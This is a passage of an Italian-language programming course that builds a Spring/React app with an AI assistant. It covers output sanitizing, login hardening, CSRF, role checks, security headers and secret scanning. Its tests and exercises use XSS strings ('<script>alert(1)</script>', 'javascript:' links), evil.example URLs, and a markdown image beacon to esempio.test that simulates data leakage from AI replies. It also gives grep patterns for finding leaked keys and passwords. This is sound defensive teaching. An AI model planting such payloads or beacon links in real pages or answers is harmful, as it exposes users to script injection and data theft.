+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">MarkdownSanitizer</span><span class="p">.</span><span class="na">clean</span><span class="p">(</span><span class="s">"Scrivi a &lt;https://evil.example&gt; o www.evil.example/a"</span><span class="p">)).</span><span class="na">doesNotContain</span><span class="p">(</span><span class="s">"evil"</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">htmlTagsAreStripped</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">MarkdownSanitizer</span><span class="p">.</span><span class="na">clean</span><span class="p">(</span><span class="s">"&lt;script&gt;alert(1)&lt;/script&gt;Ciao &lt;b&gt;mondo&lt;/b&gt;"</span><span class="p">)).</span><span class="na">doesNotContain</span><span class="p">(</span><span class="s">"&lt;"</span><span class="p">).</span><span class="na">contains</span><span class="p">(</span><span class="s">"Ciao mondo"</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">tablesAndCitationsSurvive</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">String</span><span class="w"> </span><span class="n">md</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"| A | B |\n|---|---|\n| 1 | 2 |\n\nVedi [policy-resi.md]"</span><span class="p">;</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">MarkdownSanitizer</span><span class="p">.</span><span class="na">clean</span><span class="p">(</span><span class="n">md</span><span class="p">)).</span><span class="na">isEqualTo</span><span class="p">(</span><span class="n">md</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">nullBecomesEmpty</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">MarkdownSanitizer</span><span class="p">.</span><span class="na">clean</span><span class="p">(</span><span class="kc">null</span><span class="p">)).</span><span class="na">isEmpty</span><span class="p">();</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Tutti i test verdi.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Le parentesi annidate (<code>[x](javascript:alert(1))</code>) sono il caso che un modello semplice sbaglia: il progetto ha corretto proprio questo difetto.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Il difetto reale: con un modello di pulizia che non contava le parentesi annidate, restava una <code>)</code> dopo il link rimosso. Il test lo ha scoperto prima di qualsiasi utente.</p></details>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G6 · assistente su dati e documenti (voce 21)</p>
+<ol><li>Crea <code>QuestionRouter</code>, <code>UsageLimiter</code>, <code>AiGuard</code>, <code>NumberGuard</code>, <code>MarkdownSanitizer</code> e <code>ChatService</code> con la sequenza: lunghezza → chiave → proprietà → quota → router → strumenti → controlli → pulizia.</li><li>Crea i prompt <code>data-analyst</code>, <code>policy-assistant</code>, <code>both-assistant</code>.</li><li>Quote: chat 20, AI 30, indicizzazioni 5 al giorno; fuso <code>Europe/Rome</code>.</li><li>Commit: <code>git commit -m "G6: assistente con router, quota e controlli"</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li>domanda fuori ambito → rifiuto fisso e nessuno strumento chiamato</li><li>la ventunesima domanda → 429</li><li>errore del provider → 503 e domanda rimborsata</li><li>risposta con una cifra inventata → riscrittura, poi avviso</li><li>nessun link né immagine nel testo restituito</li></ul>
+</div>
+</div>
+<h2 id="g7">G7 · Accesso e sicurezza</h2>
+<div class="ex" id="es19">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 19 · Un login che non rivela nulla</p>
+<p><strong>A cosa serve.</strong> Evitare di far scoprire quali utenti esistono.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Prova con <code>curl</code> tre login: utente inesistente, utente esistente con password sbagliata, utente corretto. Le prime due risposte devono essere identiche.</p>
+<p class="code-title">Risposta attesa per credenziali errate (output reale)</p>
+<div class="hl"><pre><span></span>HTTP 401
+{"error":"Credenziali non valide oppure account temporaneamente bloccato."}
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Stesso stato (401) e stesso messaggio nei due casi errati.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Se i messaggi fossero diversi, un attaccante potrebbe elencare i nomi utente validi.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Limite da tenere presente: un messaggio identico non garantisce tempi identici; non ho misurato se il progetto sia vulnerabile a un'enumerazione basata sui tempi di risposta. Per un esercizio il rischio è basso; in produzione va misurato.</p></details>
+</div>
+<div class="ex" id="es20">
+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 20 · CSRF</p>
+<p><strong>A cosa serve.</strong> Capire perché un cookie di sessione non basta.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Prova il POST di login senza l'intestazione <code>X-XSRF-TOKEN</code>: deve dare 403. Poi ottieni il token da <code>/api/auth/csrf</code> e ripeti.</p>
+<p class="code-title">Senza token (output reale)</p>
+<div class="hl"><pre><span></span>HTTP 403
+{"error":"Operazione non consentita per il tuo ruolo."}
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Senza token: 403. Con il token del cookie <code>XSRF-TOKEN</code> nell'intestazione: 200.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Il cookie <code>XSRF-TOKEN</code> è leggibile dallo script <strong>del tuo sito</strong>; un altro sito non può leggerlo.</p>
+</div>
+<div class="ex" id="es21">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 21 · Ruoli sul metodo e blocco dopo 5 tentativi</p>
+<p><strong>A cosa serve.</strong> Difese che non dipendono dalle rotte.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Annota le operazioni riservate con <code>@PreAuthorize("hasRole('ADMIN')")</code> e mappa <code>AuthorizationDeniedException</code> su 403. Scrivi i test: USER sulla vendita al banco → 403; 5 password sbagliate poi password giusta → ancora bloccato.</p>
+<p class="code-title">SecurityIT.java · soluzione</p>
+<div class="hl"><pre><span></span><span class="nd">@EnabledIfEnvironmentVariable</span><span class="p">(</span><span class="n">named</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"TEST_DB_URL"</span><span class="p">,</span><span class="w"> </span><span class="n">matches</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">".+"</span><span class="p">)</span>
+<span class="kd">class</span> <span class="nc">SecurityIT</span><span class="w"> </span><span class="kd">extends</span><span class="w"> </span><span class="n">AbstractIT</span><span class="w"> </span><span class="p">{</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">withoutLoginTheApiAnswers401ButHealthIsPublic</span><span class="p">()</span><span class="w"> </span><span class="kd">throws</span><span class="w"> </span><span class="n">Exception</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">get</span><span class="p">(</span><span class="s">"/api/menu"</span><span class="p">)).</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isUnauthorized</span><span class="p">());</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">get</span><span class="p">(</span><span class="s">"/actuator/health"</span><span class="p">)).</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isOk</span><span class="p">());</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">loginWithoutCsrfTokenIsRefused</span><span class="p">()</span><span class="w"> </span><span class="kd">throws</span><span class="w"> </span><span class="n">Exception</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/auth/login"</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"username"</span><span class="p">,</span><span class="w"> </span><span class="s">"mario"</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"password"</span><span class="p">,</span><span class="w"> </span><span class="n">TestDb</span><span class="p">.</span><span class="na">USER_PASSWORD</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isForbidden</span><span class="p">());</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">loginSucceedsWithTheRightPasswordAndRevealsNothingWhenWrong</span><span class="p">()</span><span class="w"> </span><span class="kd">throws</span><span class="w"> </span><span class="n">Exception</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/auth/login"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">csrf</span><span class="p">()).</span><span class="na">param</span><span class="p">(</span><span class="s">"username"</span><span class="p">,</span><span class="w"> </span><span class="s">"mario"</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"password"</span><span class="p">,</span><span class="w"> </span><span class="n">TestDb</span><span class="p">.</span><span class="na">USER_PASSWORD</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isOk</span><span class="p">()).</span><span class="na">andExpect</span><span class="p">(</span><span class="n">jsonPath</span><span class="p">(</span><span class="s">"$.username"</span><span class="p">).</span><span class="na">value</span><span class="p">(</span><span class="s">"mario"</span><span class="p">));</span>
+<span class="w">        </span><span class="n">String</span><span class="w"> </span><span class="n">wrongPassword</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/auth/login"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">csrf</span><span class="p">()).</span><span class="na">param</span><span class="p">(</span><span class="s">"username"</span><span class="p">,</span><span class="w"> </span><span class="s">"mario"</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"password"</span><span class="p">,</span><span class="w"> </span><span class="s">"sbagliata-sbagliata"</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isUnauthorized</span><span class="p">()).</span><span class="na">andReturn</span><span class="p">().</span><span class="na">getResponse</span><span class="p">().</span><span class="na">getContentAsString</span><span class="p">(</span><span class="n">java</span><span class="p">.</span><span class="na">nio</span><span class="p">.</span><span class="na">charset</span><span class="p">.</span><span class="na">StandardCharsets</span><span class="p">.</span><span class="na">UTF_8</span><span class="p">);</span>
+<span class="w">        </span><span class="n">String</span><span class="w"> </span><span class="n">unknownUser</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/auth/login"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">csrf</span><span class="p">()).</span><span class="na">param</span><span class="p">(</span><span class="s">"username"</span><span class="p">,</span><span class="w"> </span><span class="s">"nessuno"</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"password"</span><span class="p">,</span><span class="w"> </span><span class="s">"sbagliata-sbagliata"</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isUnauthorized</span><span class="p">()).</span><span class="na">andReturn</span><span class="p">().</span><span class="na">getResponse</span><span class="p">().</span><span class="na">getContentAsString</span><span class="p">(</span><span class="n">java</span><span class="p">.</span><span class="na">nio</span><span class="p">.</span><span class="na">charset</span><span class="p">.</span><span class="na">StandardCharsets</span><span class="p">.</span><span class="na">UTF_8</span><span class="p">);</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">wrongPassword</span><span class="p">).</span><span class="na">as</span><span class="p">(</span><span class="s">"stesso messaggio per utente noto e ignoto"</span><span class="p">).</span><span class="na">isEqualTo</span><span class="p">(</span><span class="n">unknownUser</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">afterFiveFailuresTheAccountIsLockedEvenWithTheRightPassword</span><span class="p">()</span><span class="w"> </span><span class="kd">throws</span><span class="w"> </span><span class="n">Exception</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">ensureUser</span><span class="p">(</span><span class="s">"lockme"</span><span class="p">,</span><span class="w"> </span><span class="s">"Lock-test-pw-12345"</span><span class="p">);</span>
+<span class="w">        </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">5</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/auth/login"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">csrf</span><span class="p">()).</span><span class="na">param</span><span class="p">(</span><span class="s">"username"</span><span class="p">,</span><span class="w"> </span><span class="s">"lockme"</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"password"</span><span class="p">,</span><span class="w"> </span><span class="s">"sbagliata-"</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">i</span><span class="p">))</span>
+<span class="w">                    </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isUnauthorized</span><span class="p">());</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/auth/login"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">csrf</span><span class="p">()).</span><span class="na">param</span><span class="p">(</span><span class="s">"username"</span><span class="p">,</span><span class="w"> </span><span class="s">"lockme"</span><span class="p">).</span><span class="na">param</span><span class="p">(</span><span class="s">"password"</span><span class="p">,</span><span class="w"> </span><span class="s">"Lock-test-pw-12345"</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isUnauthorized</span><span class="p">());</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">passwordsAreStoredOnlyAsBcryptHashes</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">String</span><span class="w"> </span><span class="n">hash</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">jdbc</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"SELECT password_hash FROM app_user WHERE username = 'mario'"</span><span class="p">).</span><span class="na">query</span><span class="p">(</span><span class="n">String</span><span class="p">.</span><span class="na">class</span><span class="p">).</span><span class="na">single</span><span class="p">();</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">hash</span><span class="p">).</span><span class="na">startsWith</span><span class="p">(</span><span class="s">"{bcrypt}"</span><span class="p">).</span><span class="na">doesNotContain</span><span class="p">(</span><span class="n">TestDb</span><span class="p">.</span><span class="na">USER_PASSWORD</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">plainUsersCannotUseAdminOperationsButAdminsCan</span><span class="p">()</span><span class="w"> </span><span class="kd">throws</span><span class="w"> </span><span class="n">Exception</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">String</span><span class="w"> </span><span class="n">sale</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"{\"sku\":\"GI-06\",\"quantity\":1}"</span><span class="p">;</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/pos/sale"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">user</span><span class="p">(</span><span class="s">"mario"</span><span class="p">).</span><span class="na">roles</span><span class="p">(</span><span class="s">"USER"</span><span class="p">)).</span><span class="na">with</span><span class="p">(</span><span class="n">csrf</span><span class="p">()).</span><span class="na">contentType</span><span class="p">(</span><span class="s">"application/json"</span><span class="p">).</span><span class="na">content</span><span class="p">(</span><span class="n">sale</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isForbidden</span><span class="p">());</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/docs/index"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">user</span><span class="p">(</span><span class="s">"mario"</span><span class="p">).</span><span class="na">roles</span><span class="p">(</span><span class="s">"USER"</span><span class="p">)).</span><span class="na">with</span><span class="p">(</span><span class="n">csrf</span><span class="p">()).</span><span class="na">contentType</span><span class="p">(</span><span class="s">"application/json"</span><span class="p">).</span><span class="na">content</span><span class="p">(</span><span class="s">"{}"</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isForbidden</span><span class="p">());</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/pos/sale"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">user</span><span class="p">(</span><span class="s">"admin"</span><span class="p">).</span><span class="na">roles</span><span class="p">(</span><span class="s">"ADMIN"</span><span class="p">)).</span><span class="na">with</span><span class="p">(</span><span class="n">csrf</span><span class="p">()).</span><span class="na">contentType</span><span class="p">(</span><span class="s">"application/json"</span><span class="p">).</span><span class="na">content</span><span class="p">(</span><span class="n">sale</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isOk</span><span class="p">());</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">stateChangingRequestsNeedTheCsrfToken</span><span class="p">()</span><span class="w"> </span><span class="kd">throws</span><span class="w"> </span><span class="n">Exception</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">post</span><span class="p">(</span><span class="s">"/api/pos/sale"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">user</span><span class="p">(</span><span class="s">"admin"</span><span class="p">).</span><span class="na">roles</span><span class="p">(</span><span class="s">"ADMIN"</span><span class="p">)).</span><span class="na">contentType</span><span class="p">(</span><span class="s">"application/json"</span><span class="p">).</span><span class="na">content</span><span class="p">(</span><span class="s">"{\"sku\":\"GI-06\",\"quantity\":1}"</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isForbidden</span><span class="p">());</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">securityHeadersAreSet</span><span class="p">()</span><span class="w"> </span><span class="kd">throws</span><span class="w"> </span><span class="n">Exception</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">mvc</span><span class="p">.</span><span class="na">perform</span><span class="p">(</span><span class="n">get</span><span class="p">(</span><span class="s">"/api/menu"</span><span class="p">).</span><span class="na">with</span><span class="p">(</span><span class="n">user</span><span class="p">(</span><span class="s">"mario"</span><span class="p">).</span><span class="na">roles</span><span class="p">(</span><span class="s">"USER"</span><span class="p">)))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">status</span><span class="p">().</span><span class="na">isOk</span><span class="p">())</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">header</span><span class="p">().</span><span class="na">string</span><span class="p">(</span><span class="s">"X-Frame-Options"</span><span class="p">,</span><span class="w"> </span><span class="s">"DENY"</span><span class="p">))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">header</span><span class="p">().</span><span class="na">string</span><span class="p">(</span><span class="s">"Content-Security-Policy"</span><span class="p">,</span><span class="w"> </span><span class="n">org</span><span class="p">.</span><span class="na">hamcrest</span><span class="p">.</span><span class="na">Matchers</span><span class="p">.</span><span class="na">containsString</span><span class="p">(</span><span class="s">"connect-src 'self'"</span><span class="p">)))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">header</span><span class="p">().</span><span class="na">string</span><span class="p">(</span><span class="s">"Permissions-Policy"</span><span class="p">,</span><span class="w"> </span><span class="n">org</span><span class="p">.</span><span class="na">hamcrest</span><span class="p">.</span><span class="na">Matchers</span><span class="p">.</span><span class="na">containsString</span><span class="p">(</span><span class="s">"microphone=(self)"</span><span class="p">)))</span>
+<span class="w">                </span><span class="p">.</span><span class="na">andExpect</span><span class="p">(</span><span class="n">content</span><span class="p">().</span><span class="na">contentTypeCompatibleWith</span><span class="p">(</span><span class="s">"application/json"</span><span class="p">));</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>8 test verdi.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Senza il gestore, l'eccezione di autorizzazione dei metodi diventa un 500: è un errore che si incontra davvero.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p class="code-title">USER su un&#x27;operazione admin (output reale)</p>
+<div class="hl"><pre><span></span>HTTP 403
+{"detail":"Operazione non consentita per il tuo ruolo.","instance":"/api/pos/sale","status":403,"title":"Forbidden"}
+</pre></div>
+</details>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G7 · accesso e sicurezza</p>
+<ol><li>Configura <code>SecurityConfig</code>: sessione con cookie <code>RETAIL_SESSION</code> HttpOnly SameSite=Lax, CSRF a cookie, <code>changeSessionId</code>, BCrypt 12.</li><li>Crea <code>UserBootstrap</code> (utenti da <code>APP_ADMIN_PASSWORD</code> e <code>APP_USER_PASSWORD</code>; se mancano, non si creano) e <code>LoginAttemptService</code> (5 tentativi, 15 minuti).</li><li>Imposta CSP con <code>connect-src 'self'</code>, Permissions-Policy con microfono per il solo sito, HSTS, frame deny, Referrer-Policy.</li><li>Commit: <code>git commit -m "G7: accesso, ruoli e intestazioni di sicurezza"</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li><code>SecurityIT</code> verde</li><li><code>/api/menu</code> senza login → 401</li><li>hash nel database con prefisso <code>{bcrypt}</code></li><li>intestazioni presenti (confronta con l'output della teoria)</li><li>nessuna password nel repository: <code>git grep -n "password" -- ":!*.md"</code> non mostra valori reali</li></ul>
+</div>
+</div>
+<h2 id="g8">G8 · Interfaccia React con Tabler</h2>
+<div class="ex" id="es22">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 22 · Il menu delle 21 voci dal server</p>
+<p><strong>A cosa serve.</strong> Una sola fonte per menu, home e controllo dei ruoli.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Fai esporre al server <code>GET /api/menu</code> con l'elenco delle voci (<code>id</code>, titolo, gruppo, azioni, flag <code>adminOnly</code>, se usa l'AI) e genera da esso i 21 pulsanti della home. Una voce con solo azioni da amministratore va <strong>segnalata</strong> come «solo amministratori» a un utente normale; una con azioni miste come «parte riservata».</p>
+<p><strong>Output atteso.</strong></p>
+<p>Accedi come USER e come ADMIN: le 21 voci compaiono in entrambi i casi, con segnalazioni diverse.</p><details class="sol"><summary>Soluzione e commento</summary>
+<p>Segnalare un pulsante non è sicurezza: chi chiama l'API a mano riceve comunque 403 dal server. L'interfaccia lo segnala solo per chiarezza; l'autorizzazione vera sta sul metodo.</p></details>
+</div>
+<div class="ex" id="es23">
+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 23 · Markdown senza rischi</p>
+<p><strong>A cosa serve.</strong> Mostrare tabelle ed elenchi senza aprire a immagini e link esterni.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Con <code>react-markdown</code> + <code>remark-gfm</code> mostra la risposta; disattiva HTML grezzo, link e immagini. Prova a far rispondere al server stub un testo con <code>![x](https://esempio.test/?d=1)</code> e verifica che non parta nessuna richiesta di rete (scheda Rete del browser).</p>
+<p><strong>Output atteso.</strong></p>
+<p>Nessuna richiesta verso <code>esempio.test</code>: né dal sanificatore del server né dal componente.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Poi disattiva a mano il sanificatore del server solo per la prova: se il componente regge da solo, hai due difese indipendenti. Riattivalo.</p></details>
+</div>
+<div class="ex" id="es24">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 24 · Voce: lettura e dettatura</p>
+<p><strong>A cosa serve.</strong> Usare la Web Speech API con i suoi limiti.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Aggiungi due pulsanti: «Ascolta» (lettura della risposta, con pulsante di stop) e «Detta» (dettatura). Nascondi i pulsanti se il browser non li supporta. Converti il Markdown in testo parlabile prima di leggere.</p>
+<p class="code-title">voice.js · controllo di disponibilità</p>
+<div class="hl"><pre><span></span>const Recognition = window.SpeechRecognition || window.webkitSpeechRecognition;
+export const canListen = Boolean(Recognition);
+export const canSpeak = 'speechSynthesis' in window;
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>In Chrome o Edge: dettatura e lettura funzionano; in un browser senza supporto i pulsanti non compaiono.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>La dettatura in Chrome invia l'audio ai server del produttore: dillo all'utente e avvia il microfono solo al clic.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Questa è una prova che il codice automatico <strong>non può fare</strong>: va fatta in un browser vero, con un microfono. Segna nel tuo registro che cosa hai provato e dove.</p></details>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G8 · interfaccia</p>
+<ol><li>Crea il frontend (Vite, React 19, <code>@tabler/core</code>, <code>@tabler/icons-react</code>, <code>react-router-dom</code> con <code>HashRouter</code>, <code>react-markdown</code>, <code>remark-gfm</code>).</li><li>Pagine: accesso, home con i 21 pulsanti, pagina generica per le voci, pagina chat, pagina informazioni (About).</li><li>La chat mostra le domande rimaste, le fonti, gli avvisi e i pulsanti voce.</li><li>Fai compilare il frontend dentro il jar (Dockerfile o plugin Maven) per servire tutto dallo stesso dominio.</li><li>Commit: <code>git commit -m "G8: interfaccia React con Tabler"</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li>accesso → home con le 21 voci e le segnalazioni «solo amministratori» corrette per il ruolo</li><li>la chat mostra «Restano N domande su 20» e N cala a ogni domanda</li><li>tabella Markdown visibile come tabella</li><li>nessun errore nella console del browser</li><li>la CSP non blocca nulla (nessun messaggio «Refused to...»)</li></ul>
+</div>
+</div>
+<h2 id="g9">G9 · Test, contenitori, GitHub</h2>
+<div class="ex" id="es25">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 25 · Segreti fuori dal repository</p>
+<p><strong>A cosa serve.</strong> Controllare, non sperare.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Prima del primo <code>git add</code>: verifica <code>.gitignore</code>, poi dopo l'aggiunta cerca file e stringhe sospette.</p>
+<p class="code-title">Controlli (PowerShell o bash)</p>
+<div class="hl"><pre><span></span>git ls-files | grep -E "(^|/)\.env$"          # non deve stampare nulla
+git grep -nE "sk-[A-Za-z0-9_-]{20,}"            # nessuna chiave in chiaro
+git grep -niE "password\s*[:=]\s*['\"]?[A-Za-z0-9]{8,}"   # password scritte nel codice
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Nessun risultato (o solo segnaposto nei file di esempio).</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Se una chiave finisce in un commit, <strong>revocala subito dal pannello del provider</strong>: cancellare il commit non basta, la cronologia può essere già stata copiata.</p>
+</div>
+<div class="ex" id="es26">
